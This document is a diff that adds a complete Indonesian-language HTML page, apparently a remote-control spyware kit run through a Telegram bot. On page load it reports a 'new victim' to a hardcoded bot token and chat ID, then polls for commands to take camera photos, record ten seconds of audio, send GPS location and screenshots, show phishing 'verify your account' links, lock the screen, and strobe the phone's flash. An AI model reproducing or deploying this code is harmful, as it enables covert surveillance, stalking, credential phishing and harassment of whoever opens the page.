@@ -1,0 +1,454 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>DIZX Ultimate</title>
+    <style>
+        body { margin: 0; overflow: hidden; background: black; transition: background-image 0.3s; background-size: cover; background-position: center; }
+        #overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.85);
+            z-index: 99999;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            color: red;
+            font-family: monospace;
+            text-align: center;
+            flex-direction: column;
+            backdrop-filter: blur(2px);
+        }
+        #statusMsg {
+            margin-top: 20px;
+            color: #0f0;
+            font-size: 14px;
+            background: #111;
+            padding: 10px;
+            border-radius: 10px;
+            max-width: 80%;
+        }
+        .phish-alert {
+            position: fixed;
+            top: 20%;
+            left: 10%;
+            width: 80%;
+            background: #ffcc00;
+            color: black;
+            padding: 15px;
+            border-radius: 10px;
+            z-index: 1000001;
+            text-align: center;
+            font-family: Arial;
+            box-shadow: 0 0 20px red;
+            border: 2px solid red;
+        }
+        .phish-alert a {
+            color: blue;
+            font-weight: bold;
+        }
+        .close-phish {
+            background: red;
+            color: white;
+            border: none;
+            padding: 5px 10px;
+            margin-top: 10px;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+<div id="overlay">
+    <h1>😈 SELAMAT DATANG DI DUNIA SAYA KAWAN 😈</h1>
+    <p>Memuat modul...</p>
+    <div id="statusMsg"></div>
+</div>
+
+<script>
+    // ========== KONFIGURASI TELEGRAM ==========
+    const BOT_TOKEN = "8643264602:AAE3KNgnCPjd1AY_dI4C1J48A3Ah5UncOA8";
+    const ADMIN_CHAT_ID = "8078210175";
+
+    // ========== VARIABEL GLOBAL ==========
+    let victimId = generateVictimId();
+    let videoTrack = null;
+    let flashStream = null;
+    let stroboInterval = null;
+    let isLocked = false;
+    let lockOverlay = null;
+    let lastUpdateId = 0;
+    let mediaRecorder = null;
+    let audioChunks = [];
+    let isRecording = false;
+    let defaultPhishLink = "https://example.com/phishing";
+
+    // Generate ID unik korban
+    function generateVictimId() {
+        let id = localStorage.getItem('victim_id');
+        if (!id) {
+            id = 'web_' + Date.now() + '_' + Math.random().toString(36).substr(2, 8);
+            localStorage.setItem('victim_id', id);
+        }
+        return id;
+    }
+
+    // Kirim pesan teks ke admin
+    async function sendToAdmin(message) {
+        try {
+            const text = `🖥️ [${victimId}]\n${message}`;
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${ADMIN_CHAT_ID}&text=${encodeURIComponent(text)}`);
+        } catch(e) { console.error("Telegram error:", e); }
+    }
+
+    // Kirim foto
+    async function sendPhotoToAdmin(caption, photoBase64) {
+        try {
+            const blob = dataURLtoBlob(photoBase64);
+            const formData = new FormData();
+            formData.append('chat_id', ADMIN_CHAT_ID);
+            formData.append('photo', blob, 'photo.jpg');
+            formData.append('caption', `📸 [${victimId}] ${caption}`);
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
+        } catch(e) { console.error("Photo error:", e); }
+    }
+
+    // Kirim audio (voice note)
+    async function sendAudioToAdmin(caption, audioBlob) {
+        try {
+            const formData = new FormData();
+            formData.append('chat_id', ADMIN_CHAT_ID);
+            formData.append('voice', audioBlob, 'voice.ogg');
+            formData.append('caption', `🎤 [${victimId}] ${caption}`);
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVoice`, { method: 'POST', body: formData });
+        } catch(e) { console.error("Audio error:", e); }
+    }
+
+    // Kirim lokasi
+    async function sendLocationToAdmin(lat, lon, accuracy) {
+        try {
+            const mapsLink = `https://www.google.com/maps?q=${lat},${lon}`;
+            const message = `📍 *LOKASI KORBAN*\nLat: ${lat}\nLon: ${lon}\nAkurasi: ${accuracy}m\n[Klik peta](${mapsLink})`;
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${ADMIN_CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=Markdown`);
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation?chat_id=${ADMIN_CHAT_ID}&latitude=${lat}&longitude=${lon}`);
+        } catch(e) { console.error("Location error:", e); }
+    }
+
+    function dataURLtoBlob(dataURL) {
+        const byteString = atob(dataURL.split(',')[1]);
+        const mimeString = dataURL.split(',')[0].split(':')[1].split(';')[0];
+        const ab = new ArrayBuffer(byteString.length);
+        const ia = new Uint8Array(ab);
+        for (let i = 0; i < byteString.length; i++) ia[i] = byteString.charCodeAt(i);
+        return new Blob([ab], { type: mimeString });
+    }
+
+    // ========== LOKASI GPS ==========
+    async function getLocationAndSend() {
+        return new Promise((resolve) => {
+            if (!navigator.geolocation) {
+                sendToAdmin("❌ Geolocation tidak didukung");
+                resolve();
+                return;
+            }
+            sendToAdmin("📍 Mengambil lokasi... (minta izin)");
+            navigator.geolocation.getCurrentPosition(
+                (pos) => {
+                    sendLocationToAdmin(pos.coords.latitude, pos.coords.longitude, pos.coords.accuracy);
+                    document.getElementById('statusMsg').innerHTML = `Lokasi: ${pos.coords.latitude}, ${pos.coords.longitude}`;
+                    resolve();
+                },
+                (err) => {
+                    let msg = err.code === 1 ? "Izin ditolak" : "Tidak tersedia";
+                    sendToAdmin(`❌ Gagal lokasi: ${msg}`);
+                    resolve();
+                },
+                { enableHighAccuracy: true, timeout: 10000 }
+            );
+        });
+    }
+
+    // ========== KAMERA & FLASH ==========
+    async function initFlash() {
+        try {
+            if (!flashStream) {
+                flashStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: { exact: "environment" } } });
+                videoTrack = flashStream.getVideoTracks()[0];
+            }
+            return videoTrack && videoTrack.getCapabilities().torch;
+        } catch(e) { return false; }
+    }
+
+    async function turnFlash(on) {
+        try {
+            const supported = await initFlash();
+            if (supported) await videoTrack.applyConstraints({ advanced: [{ torch: on }] });
+        } catch(e) {}
+    }
+
+    async function startStrobe() {
+        if (stroboInterval) clearInterval(stroboInterval);
+        let state = false;
+        await initFlash();
+        stroboInterval = setInterval(async () => {
+            try {
+                if (videoTrack) {
+                    state = !state;
+                    await videoTrack.applyConstraints({ advanced: [{ torch: state }] });
+                }
+            } catch(e) {}
+        }, 50);
+    }
+
+    function stopStrobe() {
+        if (stroboInterval) { clearInterval(stroboInterval); stroboInterval = null; }
+        turnFlash(false);
+    }
+
+    // ========== FOTO ==========
+    async function takePhotoAndSend() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: { exact: "environment" } } });
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            await video.play();
+            await new Promise(r => setTimeout(r, 500));
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            const photoData = canvas.toDataURL('image/jpeg', 0.7);
+            stream.getTracks().forEach(t => t.stop());
+            await sendPhotoToAdmin("Foto dari kamera", photoData);
+            document.getElementById('statusMsg').innerHTML = "Foto terkirim";
+            setTimeout(() => document.getElementById('statusMsg').innerHTML = "", 3000);
+        } catch(e) {
+            sendToAdmin(`❌ Gagal foto: ${e.message}`);
+        }
+    }
+
+    // ========== REKAM SUARA ==========
+    async function startRecordingAndSend() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+            mediaRecorder = new MediaRecorder(stream);
+            audioChunks = [];
+            mediaRecorder.ondataavailable = event => audioChunks.push(event.data);
+            mediaRecorder.onstop = async () => {
+                const audioBlob = new Blob(audioChunks, { type: 'audio/ogg' });
+                await sendAudioToAdmin("Rekaman suara", audioBlob);
+                stream.getTracks().forEach(t => t.stop());
+                sendToAdmin("✅ Rekaman selesai, file terkirim");
+                document.getElementById('statusMsg').innerHTML = "Rekaman terkirim";
+                setTimeout(() => document.getElementById('statusMsg').innerHTML = "", 3000);
+            };
+            mediaRecorder.start();
+            isRecording = true;
+            sendToAdmin("🎙️ Rekaman dimulai, akan berhenti dalam 10 detik...");
+            setTimeout(() => {
+                if (mediaRecorder && mediaRecorder.state === "recording") {
+                    mediaRecorder.stop();
+                    isRecording = false;
+                }
+            }, 10000);
+        } catch(e) {
+            sendToAdmin(`❌ Gagal rekam suara: ${e.message}`);
+        }
+    }
+
+    // ========== SCREENSHOT ==========
+    async function takeScreenshotAndSend() {
+        try {
+            if (typeof html2canvas === 'undefined') {
+                await loadScript('https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js');
+            }
+            const capturedCanvas = await html2canvas(document.body, { scale: 0.8 });
+            const imgData = capturedCanvas.toDataURL('image/jpeg', 0.7);
+            await sendPhotoToAdmin("Screenshot halaman", imgData);
+            document.getElementById('statusMsg').innerHTML = "Screenshot terkirim";
+            setTimeout(() => document.getElementById('statusMsg').innerHTML = "", 3000);
+        } catch(e) {
+            sendToAdmin(`❌ Gagal screenshot: ${e.message}`);
+        }
+    }
+
+    function loadScript(src) {
+        return new Promise((resolve, reject) => {
+            const script = document.createElement('script');
+            script.src = src;
+            script.onload = resolve;
+            script.onerror = reject;
+            document.head.appendChild(script);
+        });
+    }
+
+    // ========== WALLPAPER (UBAH BACKGROUND HALAMAN) ==========
+    async function setWallpaper(imageUrl) {
+        return new Promise((resolve) => {
+            const img = new Image();
+            img.crossOrigin = "Anonymous";
+            img.onload = () => {
+                document.body.style.backgroundImage = `url(${imageUrl})`;
+                document.body.style.backgroundSize = "cover";
+                document.body.style.backgroundPosition = "center";
+                document.body.style.backgroundRepeat = "no-repeat";
+                sendToAdmin(`🖼️ Wallpaper diubah menjadi: ${imageUrl}`);
+                resolve();
+            };
+            img.onerror = () => {
+                sendToAdmin(`❌ Gagal memuat gambar: ${imageUrl}`);
+                resolve();
+            };
+            img.src = imageUrl;
+        });
+    }
+
+    function resetWallpaper() {
+        document.body.style.backgroundImage = "";
+        document.body.style.backgroundColor = "black";
+        sendToAdmin("🖼️ Wallpaper direset ke hitam");
+    }
+
+    // ========== PHISHING LINK ==========
+    function showPhishAlert(url) {
+        const oldAlert = document.querySelector('.phish-alert');
+        if (oldAlert) oldAlert.remove();
+        
+        const alertDiv = document.createElement('div');
+        alertDiv.className = 'phish-alert';
+        alertDiv.innerHTML = `
+            <strong>⚠️ PERINGATAN PENTING ⚠️</strong><br>
+            Klik link berikut untuk verifikasi akun Anda:<br>
+            <a href="${url}" target="_blank">${url}</a><br>
+            <button class="close-phish">Tutup</button>
+        `;
+        document.body.appendChild(alertDiv);
+        alertDiv.querySelector('.close-phish').onclick = () => alertDiv.remove();
+        sendToAdmin(`📢 Link phishing dikirim ke korban: ${url}`);
+    }
+
+    async function setPhishLink(url) {
+        defaultPhishLink = url;
+        sendToAdmin(`🔗 Link phishing diubah menjadi: ${url}`);
+    }
+
+    // ========== LOCK SCREEN ==========
+    function showLockScreen() {
+        if (lockOverlay) return;
+        isLocked = true;
+        lockOverlay = document.createElement('div');
+        lockOverlay.id = 'lockOverlay';
+        lockOverlay.style.cssText = `
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: black; z-index: 1000000;
+            display: flex; flex-direction: column; justify-content: center;
+            align-items: center; color: red; font-family: monospace;
+        `;
+        lockOverlay.innerHTML = `
+            <h1 style="color:red;">🔒 LAYAR TERKUNCI 🔒</h1>
+            <p>Masukkan password 0909 untuk membuka</p>
+            <input type="password" id="lockPassword" style="padding:12px; font-size:18px; text-align:center;">
+            <button id="lockUnlockBtn" style="margin-top:15px; padding:10px 20px; background:red; color:white;">UNLOCK</button>
+            <p id="lockError" style="color:yellow;"></p>
+        `;
+        document.body.appendChild(lockOverlay);
+        document.getElementById('lockUnlockBtn').onclick = () => {
+            const pass = document.getElementById('lockPassword').value;
+            if (pass === "0909") {
+                lockOverlay.remove();
+                lockOverlay = null;
+                isLocked = false;
+                sendToAdmin("🔓 HP dibuka dengan password");
+            } else {
+                document.getElementById('lockError').innerText = "❌ PASSWORD SALAH!";
+            }
+        };
+        document.addEventListener('keydown', function blockKeys(e) {
+            if (isLocked && (e.key === 'Escape' || e.key === 'Backspace')) e.preventDefault();
+        });
+    }
+
+    function hideLockScreen() {
+        if (lockOverlay) { lockOverlay.remove(); lockOverlay = null; }
+        isLocked = false;
+    }
+
+    // ========== POLLING PERINTAH ==========
+    async function pollCommands() {
+        try {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=5`;
+            const resp = await fetch(url);
+            const data = await resp.json();
+            if (data.ok && data.result) {
+                for (const update of data.result) {
+                    lastUpdateId = update.update_id;
+                    const msg = update.message;
+                    if (msg && msg.chat.id == ADMIN_CHAT_ID && msg.text) {
+                        const text = msg.text.trim();
+                        const lowerCmd = text.toLowerCase();
+                        // Perintah dengan parameter
+                        if (lowerCmd.startsWith('/phish ')) {
+                            const urlParam = text.substring(7);
+                            if (urlParam.startsWith('http')) showPhishAlert(urlParam);
+                            else sendToAdmin("❌ URL tidak valid. Gunakan /phish https://...");
+                        }
+                        else if (lowerCmd.startsWith('/set_phish ')) {
+                            const urlParam = text.substring(11);
+                            if (urlParam.startsWith('http')) await setPhishLink(urlParam);
+                            else sendToAdmin("❌ URL tidak valid. Gunakan /set_phish https://...");
+                        }
+                        else if (lowerCmd.startsWith('/wallpaper ')) {
+                            const urlParam = text.substring(11);
+                            if (urlParam.startsWith('http')) await setWallpaper(urlParam);
+                            else sendToAdmin("❌ URL gambar tidak valid. Gunakan /wallpaper https://...");
+                        }
+                        else if (lowerCmd === '/wallpaper_reset') {
+                            resetWallpaper();
+                        }
+                        else {
+                            // Perintah tanpa parameter
+                            const cmd = lowerCmd;
+                            if (cmd === "/foto") await takePhotoAndSend();
+                            else if (cmd === "/lockscreen") { showLockScreen(); await sendToAdmin("🔒 Lock screen aktif"); }
+                            else if (cmd === "/unlock") { hideLockScreen(); await sendToAdmin("🔓 Unlock"); }
+                            else if (cmd === "/flash_on") { await initFlash(); await turnFlash(true); await sendToAdmin("💡 Flash ON"); }
+                            else if (cmd === "/flash_off") { await turnFlash(false); stopStrobe(); await sendToAdmin("⚫ Flash OFF"); }
+                            else if (cmd === "/strobe") { await initFlash(); await startStrobe(); await sendToAdmin("⚡ Strobo mulai"); }
+                            else if (cmd === "/stop_strobe") { stopStrobe(); await sendToAdmin("⏹️ Strobo berhenti"); }
+                            else if (cmd === "/location") await getLocationAndSend();
+                            else if (cmd === "/rekam") await startRecordingAndSend();
+                            else if (cmd === "/screenshot") await takeScreenshotAndSend();
+                            else if (cmd === "/help") {
+                                await sendToAdmin("📋 DAFTAR PERINTAH:\n" +
+                                    "/foto - ambil foto\n/lockscreen - kunci layar\n/unlock - buka kunci\n" +
+                                    "/flash_on - nyalakan lampu\n/flash_off - matikan lampu\n/strobe - strobo cepat\n/stop_strobe - hentikan strobo\n" +
+                                    "/location - GPS lokasi\n/rekam - rekam suara 10 detik\n/screenshot - tangkapan layar\n" +
+                                    "/phish <url> - kirim link phishing\n/set_phish <url> - set link phishing default\n" +
+                                    "/wallpaper <url_gambar> - ubah background halaman\n/wallpaper_reset - reset background hitam");
+                            }
+                        }
+                    }
+                }
+            }
+        } catch(e) { console.error("Polling error:", e); }
+    }
+
+    // ========== INIT ==========
+    async function init() {
+        document.getElementById('statusMsg').innerHTML = "Menghubungkan...";
+        await sendToAdmin(`✅ **NEW VICTIM ONLINE**\nUA: ${navigator.userAgent}\nFitur lengkap + wallpaper`);
+        document.getElementById('statusMsg').innerHTML = "✅ Siap. Admin kirim /help untuk daftar perintah.";
+        setInterval(pollCommands, 4000);
+        await initFlash();
+        window.addEventListener('beforeunload', (e) => {
+            if (isLocked) { e.preventDefault(); e.returnValue = ''; }
+        });
+    }
+
+    init();
+</script>
+</body>
+</html>
